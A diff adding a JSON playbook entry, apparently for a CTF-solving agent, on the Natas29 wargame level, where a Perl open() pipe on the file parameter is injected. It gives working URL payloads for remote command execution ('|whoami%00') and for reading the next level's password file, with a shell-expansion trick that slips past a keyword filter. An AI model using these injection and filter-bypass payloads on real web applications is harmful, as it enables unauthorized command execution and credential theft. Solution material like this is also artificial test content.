@@ -1,0 +1,32 @@
+{
+  "id": "web-natas29-perl-open-pipe",
+  "category": "web-command-injection",
+  "title": "Natas29：index.pl file 参数 Perl open() 管道注入（|cmd%00）读 natas30",
+  "tags": [
+    "web",
+    "natas",
+    "perl",
+    "open",
+    "管道注入",
+    "command injection",
+    "%00"
+  ],
+  "triggers": [
+    "natas29",
+    "index.pl",
+    "name=\"file\"",
+    "perl underground",
+    "p3Rl rit3"
+  ],
+  "skill": "command-injection",
+  "budget": 2,
+  "playbook": [
+    "index.pl 用 Perl open() 读 file 参数；mode 为 `|` 时把文件名当命令管道执行（open($fh, \"|CMD\")）",
+    "RCE：GET `/index.pl?file=|whoami%00` 会执行 whoami（%00 截断字符串）",
+    "读 natas30：GET `/index.pl?file=|cat /etc/nat$(:)as_webpass/nat$(:)as30%00`；`nat$(:)as` 让 shell 展开为 natas，绕过 \"meeeeeep!\" 的 natas 过滤",
+    "在**一个 run_python 脚本**里 GET（file 值末尾带 \\x00 让 requests 编码成 %00），正则取 32 位口令；不要解压附件/解码首页"
+  ],
+  "lesson": "natas29 用 Perl open() 的管道 mode，file 参数可控；|cmd%00 实现 RCE，用 nat$(:)as 绕过 natas 过滤读取 natas30 口令。",
+  "applicability": "授权 CTF/Natas 中 Perl open($fh,\"|CMD\") 管道注入的题。",
+  "status": "curated"
+}
